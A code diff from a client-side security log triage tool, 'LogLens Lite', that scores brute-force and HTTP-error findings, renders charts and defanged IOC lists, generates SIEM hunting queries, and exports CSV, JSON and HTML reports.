+              ruleId: ruleKey,
+              ruleName: ruleObj.name,
+              cat: ruleObj.cat,
+              ip: primaryIp,
+              ips: uniqueLineIps,
+              snippet: line.length > 360 ? line.slice(0, 360) + "…" : line
+            });
+          }
+        }
+
+        // Flag HTTP 401/403/500 spikes as subtle error events if not already matched
+        if (httpCode && (httpCode === "401" || httpCode === "403" || httpCode === "500") && !lineFlagged) {
+          lineFlagged = true;
+          const isAuth = httpCode === "401" || httpCode === "403";
+          if (primaryIp && isAuth) ipMap.get(primaryIp).fails++;
+          const ruleKey = isAuth ? "http_auth_err" : "http_5xx";
+          const ruleObj = isAuth
+            ? { id: ruleKey, name: `HTTP ${httpCode} Unauthorized/Forbidden`, cat: "HTTP Anomaly", sev: "LOW",
+                desc: "Elevated 401/403 responses may indicate probing or credential guessing." }
+            : { id: ruleKey, name: `HTTP ${httpCode} Server Error`, cat: "HTTP Anomaly", sev: "MEDIUM",
+                desc: "Server 5xx errors during suspicious traffic can indicate successful payload disruption or SQLi errors." };
+          if (!ruleSummary.has(ruleKey)) ruleSummary.set(ruleKey, { rule: ruleObj, count: 0, ips: new Set() });
+          const rs = ruleSummary.get(ruleKey);
+          rs.count++;
+          if (primaryIp) {
+            rs.ips.add(primaryIp);
+            ipMap.get(primaryIp).maxSev = Math.max(ipMap.get(primaryIp).maxSev, SEV_ORDER[ruleObj.sev]);
+          }
+          flaggedLinesSet.add(lineNo);
+          events.push({ lineNo, sev: ruleObj.sev, ruleId: ruleKey, ruleName: ruleObj.name, cat: ruleObj.cat, ip: primaryIp, ips: uniqueLineIps, snippet: line.slice(0, 360) });
+        }
+
+        // Timeline bucket
+        const bucket = hasTimestamps
+          ? (extractBucketLabel(line) || "other")
+          : `L${Math.floor(i / chunkSize) * chunkSize + 1}–${Math.min(allLines.length, (Math.floor(i / chunkSize) + 1) * chunkSize)}`;
+        if (!buckets.has(bucket)) buckets.set(bucket, { label: bucket, total: 0, flagged: 0 });
+        const b = buckets.get(bucket);
+        b.total++;
+        if (lineFlagged) b.flagged++;
+      }
+
+      // Elevate brute-force burst finding if an IP failed >= 5 times
+      const bfIps = [...failByIp.entries()].filter(([, c]) => c >= 5);
+      if (bfIps.length > 0) {
+        ruleSummary.set("brute_force_burst", {
+          rule: {
+            id: "brute_force_burst",
+            name: "Brute-Force Burst (≥5 Failures / IP)",
+            cat: "Auth / Brute Force",
+            sev: compromisedIps.size > 0 ? "CRITICAL" : "HIGH",
+            desc: `${bfIps.length} source IP(s) generated 5 or more auth failures.`
+          },
+          bfDetail: bfIps.map(([ip, c]) => ({ ip, count: c })),
+          count: bfIps.reduce((acc, [, c]) => acc + c, 0),
+          ips: new Set(bfIps.map(([ip]) => ip))
+        });
+      }
+
+      // Sort findings by severity then count
+      const findings = [...ruleSummary.values()].sort((a, b) =>
+        (SEV_ORDER[b.rule.sev] - SEV_ORDER[a.rule.sev]) || (b.count - a.count)
+      );
+
+      // Sort top IPs
+      const topIps = [...ipMap.values()].sort((a, b) =>
+        (b.maxSev - a.maxSev) || (b.fails - a.fails) || (b.total - a.total)
+      ).slice(0, 12);
+
+      // Sort events by severity desc, then line order
+      events.sort((a, b) => (SEV_ORDER[b.sev] - SEV_ORDER[a.sev]) || (a.lineNo - b.lineNo));
+
+      // Risk Score calculation (transparent heuristic 0–100)
+      const critCount = events.filter(e => e.sev === "CRITICAL").length;
+      const highCount = events.filter(e => e.sev === "HIGH").length;
+      const medCount = events.filter(e => e.sev === "MEDIUM").length;
+      let risk = 0;
+      if (compromisedIps.size > 0) risk += 35;
+      risk += Math.min(35, critCount * 15);
+      risk += Math.min(25, highCount * 7);
+      risk += Math.min(18, medCount * 2.5);
+      if (bfIps.length > 0) risk += 15;
+      risk = Math.min(100, Math.round(risk));
+
+      const elapsedMs = Math.round(performance.now() - start);
+      const timelineArr = [...buckets.values()];
+      if (hasTimestamps) timelineArr.sort((a, b) => a.label.localeCompare(b.label));
+
+      return {
+        format,
+        totalLines: allLines.length,
+        headerSkipped,
+        flaggedLineCount: flaggedLinesSet.size,
+        elapsedMs,
+        risk,
+        hasTimestamps,
+        critCount,
+        highCount,
+        medCount,
+        lowCount: events.filter(e => e.sev === "LOW").length,
+        compromisedIps: [...compromisedIps],
+        bfIps,
+        findings,
+        topIps,
+        allIpsCount: ipMap.size,
+        events,
+        httpStatus: [...httpStatus.entries()].sort((a, b) => b[1] - a[1]),
+        timeline: timelineArr.slice(0, 24),
+        iocs: {
+          publicIps: [...iocs.publicIps].sort(),
+          privateIps: [...iocs.privateIps].sort(),
+          urls: [...iocs.urls].sort(),
+          domains: [...iocs.domains].sort(),
+          emails: [...iocs.emails].sort(),
+          hashes: [...iocs.hashes].sort(),
+          cves: [...iocs.cves].sort()
+        }
+      };
+    }
+
+    /* ================= Rendering ================= */
+    function renderAll(res) {
+      document.getElementById("resultsSection").classList.remove("hidden");
+      document.getElementById("detectedFormat").textContent = `FORMAT: ${res.format}`;
+      const hdrNote = res.headerSkipped
+        ? (currentLang === "tr" ? " • CSV başlığı atlandı" : " • CSV header skipped")
+        : "";
+      document.getElementById("analysisMeta").textContent = currentLang === "tr"
+        ? `${res.elapsedMs} ms içinde yerel olarak çözümlendi${hdrNote}`
+        : `Parsed locally in ${res.elapsedMs} ms${hdrNote}`;
+
+      // KPIs
+      document.getElementById("kpiLines").textContent = res.totalLines.toLocaleString();
+      document.getElementById("kpiRange").textContent = res.hasTimestamps && res.timeline.length
+        ? `${res.timeline[0].label} → ${res.timeline[res.timeline.length - 1].label}`
+        : `${res.findings.length} rule${res.findings.length === 1 ? "" : "s"} hit`;
+
+      const riskEl = document.getElementById("kpiRisk");
+      riskEl.textContent = `${res.risk}/100`;
+      riskEl.className = "kpi-val " + (res.risk >= 75 ? "sev-critical" : res.risk >= 45 ? "sev-high" : res.risk >= 20 ? "sev-medium" : "sev-clean");
+      const fill = document.getElementById("riskFill");
+      fill.style.width = res.risk + "%";
+      fill.style.background = res.risk >= 75 ? "#ef4444" : res.risk >= 45 ? "#f97316" : res.risk >= 20 ? "#f59e0b" : "#10b981";
+
+      document.getElementById("kpiFlagged").textContent = res.events.length.toLocaleString();
+      document.getElementById("kpiSevBreakdown").textContent = `${res.flaggedLineCount} ${currentLang === "tr" ? "satır" : (res.flaggedLineCount === 1 ? "line" : "lines")} • ${res.critCount}C · ${res.highCount}H · ${res.medCount}M · ${res.lowCount}L`;
+      document.getElementById("kpiIps").textContent = res.allIpsCount.toLocaleString();
+      document.getElementById("kpiIpSplit").textContent = `${res.iocs.publicIps.length} Public • ${res.iocs.privateIps.length} Private`;
+
+      const totalIocs = Object.values(res.iocs).reduce((a, b) => a + b.length, 0);
+      document.getElementById("kpiIocs").textContent = totalIocs.toLocaleString();
+      document.getElementById("kpiIocFoot").textContent = `${res.iocs.urls.length} URLs • ${res.iocs.domains.length} Domains • ${res.iocs.hashes.length} Hashes`;
+
+      renderTimeline(res);
+      renderTopIps(res);
+      renderFindings(res);
+      populateCategoryFilter(res);
+      currentPage = 1;
+      activeIpFilter = "";
+      renderEventsTable();
+      renderIocs(res);
+      renderQueries(res);
+    }
+
+    function renderTimeline(res) {
+      const container = document.getElementById("timelineChart");
+      document.getElementById("timelineSub").textContent = res.hasTimestamps ? "Grouped by minute" : "Grouped by line blocks";
+      const data = res.timeline;
+      if (!data.length) {
+        container.innerHTML = `<div class="card-sub">No timeline data</div>`;
+        return;
+      }
+      const maxVal = Math.max(1, ...data.map(d => d.total));
+      const barW = Math.max(res.hasTimestamps ? 32 : 54, Math.floor(540 / data.length));
+      const svgW = Math.max(540, data.length * (barW + 8) + 30);
+      const chartH = 148;
+      let bars = "";
+      data.forEach((d, idx) => {
+        const x = 18 + idx * (barW + 8);
+        const totH = Math.max(3, Math.round((d.total / maxVal) * (chartH - 28)));
+        const flgH = d.flagged ? Math.max(3, Math.round((d.flagged / maxVal) * (chartH - 28))) : 0;
+        const yTot = chartH - 20 - totH;
+        const yFlg = chartH - 20 - flgH;
+        const title = escapeHtml(`${d.label}: ${d.total} total, ${d.flagged} flagged`);
+        bars += `<g>
+          <title>${title}</title>
+          <rect x="${x}" y="${yTot}" width="${barW}" height="${totH}" rx="4" fill="#1e3a5f"></rect>
+          ${flgH ? `<rect x="${x}" y="${yFlg}" width="${barW}" height="${flgH}" rx="4" fill="#f97316"></rect>` : ""}
+          <text x="${x + barW / 2}" y="${chartH - 4}" text-anchor="middle" fill="#8fa3bf" font-size="9.5" font-family="ui-monospace,monospace">${escapeHtml(d.label.slice(0, 12))}</text>
+        </g>`;
+      });
+      container.innerHTML = `
+        <svg viewBox="0 0 ${svgW} ${chartH + 10}" width="100%" style="min-width:${Math.min(svgW, 380)}px; display:block;">
+          <line x1="12" y1="${chartH - 20}" x2="${svgW - 10}" y2="${chartH - 20}" stroke="#22304a" stroke-width="1"></line>
+          ${bars}
+        </svg>
+        <div style="display:flex; gap:14px; font-size:11px; color:var(--muted); margin-top:4px;">
+          <span><span style="display:inline-block;width:9px;height:9px;background:#1e3a5f;border-radius:2px;margin-right:4px;"></span>Total lines</span>
+          <span><span style="display:inline-block;width:9px;height:9px;background:#f97316;border-radius:2px;margin-right:4px;"></span>Flagged / suspicious</span>
+        </div>`;
+    }
+
+    function renderTopIps(res) {
+      const box = document.getElementById("topIpsChart");
+      if (!res.topIps.length) {
+        box.innerHTML = `<div class="card-sub">No IPv4 addresses detected in this log.</div>`;
+        return;
+      }
+      const maxTotal = Math.max(1, ...res.topIps.map(x => x.total));
+      box.innerHTML = res.topIps.slice(0, 8).map(item => {
+        const pct = Math.max(4, Math.round((item.total / maxTotal) * 100));
+        const fillClass = item.maxSev >= 4 ? "danger" : item.maxSev >= 3 ? "warn" : item.maxSev >= 2 ? "med" : "";
+        const badge = item.isPriv ? `<span class="badge b-priv">PRIV</span>` : `<span class="badge b-pub">PUB</span>`;
+        return `<div class="bar-row" data-ip="${escapeHtml(item.ip)}" title="Click to filter events for ${escapeHtml(item.ip)}">
+          <div class="bar-label">${escapeHtml(defang(item.ip))}</div>
+          <div class="bar-track"><div class="bar-fill ${fillClass}" style="width:${pct}%"></div></div>
+          <div class="bar-val">${item.total} ${badge}</div>
+        </div>`;
+      }).join("");
+
+      box.querySelectorAll(".bar-row").forEach(row => {
+        row.addEventListener("click", () => {
+          activeIpFilter = row.dataset.ip;
+          switchTab("events");
+          currentPage = 1;
+          renderEventsTable();
+        });
+      });
+    }
+
+    function renderFindings(res) {
+      const el = document.getElementById("findingsList");
+      if (!res.findings.length) {
+        el.innerHTML = `<div class="finding-item"><div class="finding-desc">${escapeHtml(I18N[currentLang].noFindings)}</div></div>`;
+      } else {
+        el.innerHTML = res.findings.map(f => {
+          const sevCls = f.rule.sev.toLowerCase();
+          const bCls = `b-${sevCls}`;
+          const ipList = Array.isArray(f.bfDetail)
+            ? f.bfDetail.slice(0, 5).map(x => `${defang(x.ip)} (${x.count})`).join(", ")
+            : [...f.ips].slice(0, 5).map(defang).join(", ");
+          const more = f.ips.size > 5 ? ` +${f.ips.size - 5}` : "";
+          return `<div class="finding-item f-${sevCls}">
+            <div>
+              <div class="finding-title">
+                <span class="badge ${bCls}" style="margin-right:6px;">${f.rule.sev}</span>
+                ${escapeHtml(f.rule.name)}
+              </div>
+              <div class="finding-desc">${escapeHtml(f.rule.desc)}${ipList ? ` — IPs: <code>${escapeHtml(ipList + more)}</code>` : ""}</div>
+            </div>
+            <div style="text-align:right; flex-shrink:0;">
+              <div style="font-size:18px; font-weight:800;">${f.count}</div>
+              <div class="card-sub">${escapeHtml(f.rule.cat)}</div>
+            </div>
+          </div>`;
+        }).join("");
+      }
+
+      const httpWrap = document.getElementById("httpStatusWrap");
+      const httpChart = document.getElementById("httpStatusChart");
+      if (res.httpStatus.length) {
+        httpWrap.classList.remove("hidden");
+        const maxC = Math.max(1, ...res.httpStatus.map(x => x[1]));
+        httpChart.innerHTML = res.httpStatus.map(([code, cnt]) => {
+          const pct = Math.max(5, Math.round((cnt / maxC) * 100));
+          const cls = code.startsWith("5") ? "danger" : code.startsWith("4") ? "warn" : "";
+          return `<div class="bar-row" style="cursor:default; grid-template-columns:90px 1fr 60px;">
+            <div class="bar-label">HTTP ${escapeHtml(code)}</div>
+            <div class="bar-track"><div class="bar-fill ${cls}" style="width:${pct}%"></div></div>
+            <div class="bar-val">${cnt}</div>
+          </div>`;
+        }).join("");
+      } else {
+        httpWrap.classList.add("hidden");
+      }
+    }
+
+    function populateCategoryFilter(res) {
+      const sel = document.getElementById("catFilter");
+      const cats = [...new Set(res.events.map(e => e.cat))].sort();
+      sel.innerHTML = `<option value="ALL">All Categories</option>` + cats.map(c => `<option value="${escapeHtml(c)}">${escapeHtml(c)}</option>`).join("");
+    }
+
+    function getFilteredEvents() {
+      if (!lastResult) return [];
+      const sev = document.getElementById("sevFilter").value;
+      const cat = document.getElementById("catFilter").value;
+      const q = document.getElementById("searchFilter").value.trim().toLowerCase();
+      return lastResult.events.filter(e => {
+        if (sev !== "ALL" && e.sev !== sev) return false;
+        if (cat !== "ALL" && e.cat !== cat) return false;
+        if (activeIpFilter && e.ip !== activeIpFilter && !(Array.isArray(e.ips) && e.ips.includes(activeIpFilter))) return false;
+        if (q && !(e.snippet.toLowerCase().includes(q) || e.ruleName.toLowerCase().includes(q) || e.ip.toLowerCase().includes(q))) return false;
+        return true;
+      });
+    }
+
+    function renderEventsTable() {
+      const chip = document.getElementById("ipFilterChip");
+      if (activeIpFilter) {
+        chip.classList.remove("hidden");
+        chip.innerHTML = `IP: ${escapeHtml(defang(activeIpFilter))} <button type="button" id="clearIpChip" style="background:none;border:none;color:inherit;padding:0;cursor:pointer;font-weight:800;">&times;</button>`;
+        document.getElementById("clearIpChip").onclick = () => { activeIpFilter = ""; currentPage = 1; renderEventsTable(); };
+      } else {
+        chip.classList.add("hidden");
+      }
+
+      const filtered = getFilteredEvents();
+      const totalPages = Math.max(1, Math.ceil(filtered.length / PAGE_SIZE));
+      if (currentPage > totalPages) currentPage = totalPages;
+      const start = (currentPage - 1) * PAGE_SIZE;
+      const slice = filtered.slice(start, start + PAGE_SIZE);
+
+      const tbody = document.getElementById("eventsBody");
+      if (!slice.length) {
+        tbody.innerHTML = `<tr><td colspan="5" style="text-align:center; color:var(--muted); padding:20px;">No events match the current filter.</td></tr>`;
+      } else {
+        tbody.innerHTML = slice.map(e => `
+          <tr>
+            <td style="font-family:var(--mono); color:var(--muted);">#${e.lineNo}</td>
+            <td><span class="badge b-${e.sev.toLowerCase()}">${e.sev}</span></td>
+            <td><strong>${escapeHtml(e.ruleName)}</strong><div class="card-sub">${escapeHtml(e.cat)}</div></td>
+            <td style="font-family:var(--mono); font-size:12px;">${e.ip ? escapeHtml(defang(e.ip)) : "—"}</td>
+            <td><div class="log-snippet">${escapeHtml(e.snippet)}</div></td>
+          </tr>`).join("");
+      }
+
+      document.getElementById("pageInfo").textContent = filtered.length
+        ? `Showing ${start + 1}–${Math.min(filtered.length, start + PAGE_SIZE)} of ${filtered.length}`
+        : "Showing 0";
+      document.getElementById("prevPageBtn").disabled = currentPage <= 1;
+      document.getElementById("nextPageBtn").disabled = currentPage >= totalPages;
+    }
+
+    function renderIocs(res) {
+      const defs = [
+        { key: "publicIps", label: "Public IPv4", osint: "ip" },
+        { key: "privateIps", label: "Private / Internal IPv4", osint: null },
+        { key: "urls", label: "URLs", osint: "url" },
+        { key: "domains", label: "Domains", osint: "domain" },
+        { key: "hashes", label: "Hashes (MD5 / SHA-1 / SHA-256)", osint: "hash" },
+        { key: "emails", label: "Emails", osint: null },
+        { key: "cves", label: "CVE Identifiers", osint: "cve" }
+      ];
+      const grid = document.getElementById("iocGrid");
+      grid.innerHTML = defs.map(d => {
+        const list = res.iocs[d.key];
+        const itemsHtml = list.length ? list.map(rawVal => {
+          const disp = escapeHtml(defang(rawVal));
+          let links = "";
+          if (d.osint === "ip") {
+            const q = encodeURIComponent(rawVal);
+            links = `<a href="https://www.virustotal.com/gui/ip-address/${q}" target="_blank" rel="noopener noreferrer">VT</a>`
+                  + `<a href="https://www.abuseipdb.com/check/${q}" target="_blank" rel="noopener noreferrer">Abuse</a>`
+                  + `<a href="https://www.shodan.io/host/${q}" target="_blank" rel="noopener noreferrer">Shodan</a>`;
+          } else if (d.osint === "domain") {
+            links = `<a href="https://www.virustotal.com/gui/domain/${encodeURIComponent(rawVal)}" target="_blank" rel="noopener noreferrer">VT</a>`;
+          } else if (d.osint === "hash") {
+            links = `<a href="https://www.virustotal.com/gui/file/${encodeURIComponent(rawVal)}" target="_blank" rel="noopener noreferrer">VT</a>`;
+          } else if (d.osint === "cve") {
+            links = `<a href="https://nvd.nist.gov/vuln/detail/${encodeURIComponent(rawVal)}" target="_blank" rel="noopener noreferrer">NVD</a>`;
+          }
+          return `<div class="ioc-item"><span class="ioc-text" title="${escapeHtml(rawVal)}">${disp}</span><span class="ioc-links">${links}</span></div>`;
+        }).join("") : `<div class="card-sub">None found</div>`;
+
+        return `<div class="ioc-box">
+          <div class="ioc-head">
+            <strong style="font-size:12.5px;">${d.label} (${list.length})</strong>
+            <button class="small ghost copy-ioc-cat" data-cat="${d.key}" type="button" ${list.length ? "" : "disabled"}>Copy</button>
+          </div>
+          <div class="ioc-list">${itemsHtml}</div>
+        </div>`;
+      }).join("");
+
+      grid.querySelectorAll(".copy-ioc-cat").forEach(btn => {
+        btn.addEventListener("click", () => {
+          const vals = res.iocs[btn.dataset.cat].map(defang).join("\n");
+          copyText(vals);
+          trackEvent("copy-ioc");
+        });
+      });
+    }
+
+    function renderQueries(res) {
+      const targetIps = res.iocs.publicIps.slice(0, 6);
+      const ipQuoted = targetIps.length ? targetIps.map(ip => `"${ip}"`).join(", ") : `"1.2.3.4"`;
+      const ipOr = targetIps.length ? targetIps.map(ip => `"${ip}"`).join(" OR ") : `"1.2.3.4"`;
+      const ipRegex = targetIps.length ? targetIps.map(ip => ip.replace(/\./g, "\\.")).join("|") : "1\\.2\\.3\\.4";
+
+      const queries = [
+        {
+          title: "Splunk (SPL) — Pivot on Flagged Public IPs & Auth/Web Hits",
+          code: `index=* (${ipOr})
+| stats count min(_time) as first_seen max(_time) as last_seen values(action) as actions values(status) as status_codes by src_ip, host
+| eval first_seen=strftime(first_seen,"%Y-%m-%d %H:%M:%S"), last_seen=strftime(last_seen,"%Y-%m-%d %H:%M:%S")
+| sort - count`
+        },
+        {
+          title: "Microsoft Sentinel (KQL) — Hunt Suspicious IPs Across Signin / Syslog / Firewall",
+          code: `let suspiciousIPs = dynamic([${ipQuoted}]);
+union isfuzzy=true Syslog, CommonSecurityLog, W3CIISLog, SigninLogs
+| where TimeGenerated > ago(7d)
+| where SourceIP in (suspiciousIPs) or cIP in (suspiciousIPs) or IPAddress in (suspiciousIPs)
+| summarize Events=count(), FirstSeen=min(TimeGenerated), LastSeen=max(TimeGenerated) by Type, Computer
+| order by Events desc`
+        },
+        {
+          title: "Elastic / Kibana (KQL) — Quick Filter",
+          code: `source.ip : (${ipOr}) or client.ip : (${ipOr}) or event.outcome : "failure"`
+        },
+        {
+          title: "Linux CLI (grep / awk) — Fast Server-Side Triage",
+          code: `grep -E "${ipRegex}" /var/log/auth.log /var/log/nginx/access.log 2>/dev/null | awk '{print $1, $2, $3, $9}' | sort | uniq -c | sort -nr | head -n 25`
+        }
+      ];
+
+      const container = document.getElementById("queriesContainer");
+      container.innerHTML = queries.map((q, idx) => `
+        <div style="margin-bottom:14px;">
+          <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:5px; gap:8px;">
+            <strong style="font-size:13px;">${escapeHtml(q.title)}</strong>
+            <button class="small copy-q-btn" data-qidx="${idx}" type="button">Copy Query</button>
+          </div>
+          <pre class="codebox">${escapeHtml(q.code)}</pre>
+        </div>`).join("");
+
+      container.querySelectorAll(".copy-q-btn").forEach(btn => {
+        btn.onclick = () => {
+          copyText(queries[Number(btn.dataset.qidx)].code);
+          trackEvent("copy-query");
+        };
+      });
+    }
+
+    /* ================= Exports ================= */
+    function exportCsv() {
+      if (!lastResult) return;
+      const rows = [["line", "severity", "category", "rule", "ip", "snippet"].map(csvSafe).join(",")];
+      for (const e of lastResult.events) {
+        rows.push([e.lineNo, e.sev, e.cat, e.ruleName, defang(e.ip), e.snippet].map(csvSafe).join(","));
+      }
+      downloadBlob(rows.join("\n"), "loglens-flagged-events.csv", "text/csv;charset=utf-8;");
+      trackEvent("export-csv");
+      showToast("CSV exported!");
+    }
+
+    function exportJson() {
+      if (!lastResult) return;
+      const payload = {
+        tool: "LogLens Lite v1.4",
+        generatedAt: new Date().toISOString(),
+        format: lastResult.format,
+        totalLines: lastResult.totalLines,
+        flaggedLineCount: lastResult.flaggedLineCount,
+        headerSkipped: lastResult.headerSkipped,
+        riskScore: lastResult.risk,
+        defanged: defangOn,
+        findings: lastResult.findings.map(f => ({
+          rule: f.rule.name, severity: f.rule.sev, category: f.rule.cat, count: f.count, ips: [...f.ips].map(defang)
+        })),
+        iocs: Object.fromEntries(Object.entries(lastResult.iocs).map(([k, v]) => [k, v.map(defang)])),
+        flaggedEvents: lastResult.events.slice(0, 1000).map(e => ({ ...e, ip: defang(e.ip), ips: (e.ips || []).map(defang) }))
+      };
+      downloadBlob(JSON.stringify(payload, null, 2), "loglens-triage.json", "application/json;charset=utf-8;");
+      trackEvent("export-json");
+      showToast("JSON exported!");
+    }
+
+    function exportHtmlReport() {
+      if (!lastResult) return;
+      const r = lastResult;
+      const findingsRows = r.findings.length
+        ? r.findings.map(f => `<tr><td><strong>${escapeHtml(f.rule.sev)}</strong></td><td>${escapeHtml(f.rule.name)}</td><td>${f.count}</td><td>${escapeHtml([...f.ips].slice(0, 6).map(defang).join(", "))}</td></tr>`).join("")
+        : `<tr><td colspan="4">No rules triggered.</td></tr>`;
+      const iocLines = [
+        ["Public IPs", r.iocs.publicIps],
+        ["Private IPs", r.iocs.privateIps],
+        ["URLs", r.iocs.urls],
+        ["Domains", r.iocs.domains],
+        ["Emails", r.iocs.emails],
+        ["Hashes", r.iocs.hashes],
+        ["CVEs", r.iocs.cves]
+      ].filter(([, arr]) => arr.length).map(([k, arr]) => `<h4>${escapeHtml(k)} (${arr.length})</h4><pre>${escapeHtml(arr.map(defang).join("\n"))}</pre>`).join("");
+
+      const actions = [];
+      if (r.compromisedIps.length) actions.push(`Immediately isolate / revoke sessions for accounts accessed from: ${r.compromisedIps.map(defang).join(", ")}.`);
+      if (r.bfIps.length) actions.push(`Check firewall / fail2ban blocks for brute-force IPs (${r.bfIps.length} flagged).`);
+      if (r.iocs.publicIps.length) actions.push(`Cross-check ${r.iocs.publicIps.length} extracted public IP(s) against SIEM, VirusTotal, and AbuseIPDB.`);
+      if (!actions.length) actions.push("No immediate containment trigger; archive log snapshot and monitor baseline.");
+
+      const html = `<!DOCTYPE html><html lang="en"><head><meta charset="UTF-8"><title>LogLens Triage Report</title>
+<style>body{font-family:-apple-system,Segoe UI,Roboto,sans-serif;max-width:900px;margin:28px auto;padding:0 18px;color:#0f172a;line-height:1.5}
+h1{margin:0 0 4px} .meta{color:#475569;font-size:13px;margin-bottom:20px}
+.kpis{display:flex;gap:12px;flex-wrap:wrap;margin-bottom:20px}
+.kpi{border:1px solid #cbd5e1;border-radius:8px;padding:10px 14px;min-width:130px;background:#f8fafc}
+.kpi strong{display:block;font-size:22px} table{width:100%;border-collapse:collapse;margin-bottom:18px;font-size:13px}
+th,td{border:1px solid #cbd5e1;padding:7px 9px;text-align:left} th{background:#0f172a;color:#fff}
+pre{background:#f1f5f9;padding:10px;border-radius:6px;font-size:12px;white-space:pre-wrap;word-break:break-all}
+.print-btn{padding:8px 12px;background:#0284c7;color:#fff;border:none;border-radius:6px;cursor:pointer;float:right}
+@media print{.print-btn{display:none}}</style></head><body>
+<button class="print-btn" onclick="window.print()">Print / Save PDF</button>
+<h1>LogLens — SOC Triage Report</h1>
+<div class="meta">Generated: ${escapeHtml(new Date().toUTCString())} • Format: ${escapeHtml(r.format)} • Defang: ${defangOn ? "ON" : "OFF"} • Client-side analysis (0 bytes uploaded)</div>
+<div class="kpis">
+  <div class="kpi">Lines Analyzed<strong>${r.totalLines}</strong></div>
+  <div class="kpi">Risk Score<strong>${r.risk}/100</strong></div>
+  <div class="kpi">Flagged Events<strong>${r.events.length}</strong></div>
+  <div class="kpi">Public IPs<strong>${r.iocs.publicIps.length}</strong></div>
+</div>
+<h3>Detection Findings</h3>
+<table><thead><tr><th>Severity</th><th>Rule</th><th>Count</th><th>Sample IPs</th></tr></thead><tbody>${findingsRows}</tbody></table>
+<h3>Recommended Immediate Triage Steps</h3>
+<ul>${actions.map(a => `<li>${escapeHtml(a)}</li>`).join("")}</ul>
+<h3>Extracted IOCs</h3>${iocLines || "<p>None extracted.</p>"}
+</body></html>`;
+      downloadBlob(html, "loglens-triage-report.html", "text/html;charset=utf-8;");
+      trackEvent("export-report");
+      showToast("Triage HTML report downloaded! Open & press Print → Save PDF.");
+    }
+
+    /* ================= UI Wiring ================= */
+    function switchTab(name) {
+      document.querySelectorAll(".tabs button").forEach(b => b.classList.toggle("active", b.dataset.tab === name));
+      document.querySelectorAll(".tab-panel").forEach(p => p.classList.toggle("active", p.id === `panel-${name}`));
+    }
+
+    function applyLanguage() {
+      const dict = I18N[currentLang];
+      document.querySelectorAll("[data-i18n]").forEach(el => {
+        const key = el.dataset.i18n;
+        if (!dict[key]) return;
+        if (key === "dropText") el.innerHTML = dict[key];
+        else el.textContent = dict[key];
+      });
+      document.getElementById("toggleDefangBtn").textContent = defangOn ? dict.defangBtn : dict.defangOff;
+      const st = document.getElementById("analyticsStatus");
+      st.textContent = st.dataset.analyticsActive === "1" ? dict.analyticsOn : dict.analyticsOff;
+      updateLocalStat();
+      if (lastResult) renderAll(lastResult);
+    }
+
+    function updateInputStats() {
+      const val = document.getElementById("logInput").value;
+      const lines = val ? val.split(/\r?\n/).filter(l => l.trim()).length : 0;
+      const kb = (val.length / 1024).toFixed(1);
+      document.getElementById("inputStats").textContent = `${lines.toLocaleString()} lines • ${kb} KB`;
+    }
+
+    function runAnalysis() {
+      const text = document.getElementById("logInput").value;
+      const warn = document.getElementById("warnBox");
+      warn.classList.add("hidden");
+      if (!text.trim()) {
+        showToast(I18N[currentLang].emptyInput);
+        return;
+      }
+      const probe = text.slice(0, 4000);
+      const badChars = (probe.match(/\uFFFD|\x00/g) || []).length;
+      const looksZipHeader = /^PK[\x03\x04\x05\x06\x07\x08]/.test(probe) && /_rels\/\.rels|docProps\/|word\/document\.xml|xl\/workbook\.xml/i.test(probe);
+      if (looksZipHeader || (probe.length > 0 && badChars / probe.length > 0.02)) {
+        warn.textContent = I18N[currentLang].errBinaryPaste;
+        warn.classList.remove("hidden");
+        document.getElementById("resultsSection").classList.add("hidden");
+        lastResult = null;
+        return;
+      }
+      if (text.length > 15 * 1024 * 1024) {
+        warn.textContent = "Notice: File exceeds 15 MB. Only the first 15 MB is analyzed in the browser to keep the tab responsive.";
+        warn.classList.remove("hidden");
+      }
+      const chunk = text.length > 15 * 1024 * 1024 ? text.slice(0, 15 * 1024 * 1024) : text;
+      lastResult = analyzeLogs(chunk);
+      renderAll(lastResult);
+      trackEvent("analysis-run");
+      document.getElementById("resultsSection").scrollIntoView({ behavior: "smooth", block: "start" });
+    }
+
+    function detectBinarySignature(bytes) {
+      if (!bytes || !bytes.length) return { isBinary: false, encoding: "utf-8", hint: "" };
+      const b0 = bytes[0], b1 = bytes[1], b2 = bytes[2], b3 = bytes[3];
+      // UTF-16 BOM check (allow Windows PowerShell/Event exported UTF-16 logs)
+      if (b0 === 0xFF && b1 === 0xFE) return { isBinary: false, encoding: "utf-16le", hint: "" };
+      if (b0 === 0xFE && b1 === 0xFF) return { isBinary: false, encoding: "utf-16be", hint: "" };
+      // Common binary/container magic bytes
+      if (b0 === 0x50 && b1 === 0x4B && (b2 === 0x03 || b2 === 0x05 || b2 === 0x07)) {
+        return { isBinary: true, encoding: "utf-8", hint: "ZIP / DOCX / XLSX / PPTX" };
+      }
+      if (b0 === 0xD0 && b1 === 0xCF && b2 === 0x11 && b3 === 0xE0) {
+        return { isBinary: true, encoding: "utf-8", hint: "Legacy Office DOC / XLS / PPT" };
+      }
+      if (b0 === 0x25 && b1 === 0x50 && b2 === 0x44 && b3 === 0x46) {
+        return { isBinary: true, encoding: "utf-8", hint: "PDF" };
+      }
+      if (b0 === 0x1F && b1 === 0x8B) return { isBinary: true, encoding: "utf-8", hint: "GZIP" };
+      if (b0 === 0x52 && b1 === 0x61 && b2 === 0x72 && b3 === 0x21) return { isBinary: true, encoding: "utf-8", hint: "RAR" };
+      if (b0 === 0x37 && b1 === 0x7A && b2 === 0xBC && b3 === 0xAF) return { isBinary: true, encoding: "utf-8", hint: "7Z" };
+      if (b0 === 0x89 && b1 === 0x50 && b2 === 0x4E && b3 === 0x47) return { isBinary: true, encoding: "utf-8", hint: "PNG" };
+      if (b0 === 0xFF && b1 === 0xD8 && b2 === 0xFF) return { isBinary: true, encoding: "utf-8", hint: "JPEG" };
+      if (b0 === 0x7F && b1 === 0x45 && b2 === 0x4C && b3 === 0x46) return { isBinary: true, encoding: "utf-8", hint: "ELF binary" };
+      if (b0 === 0xD4 && b1 === 0xC3 && b2 === 0xB2 && b3 === 0xA1) return { isBinary: true, encoding: "utf-8", hint: "PCAP" };
+      if (b0 === 0xA1 && b1 === 0xB2 && b2 === 0xC3 && b3 === 0xD4) return { isBinary: true, encoding: "utf-8", hint: "PCAP" };
+      // Null byte / heavy control char check
+      let ctrl = 0;
+      for (let i = 0; i < bytes.length; i++) {
+        const v = bytes[i];
+        if (v === 0x00) return { isBinary: true, encoding: "utf-8", hint: "binary null bytes" };
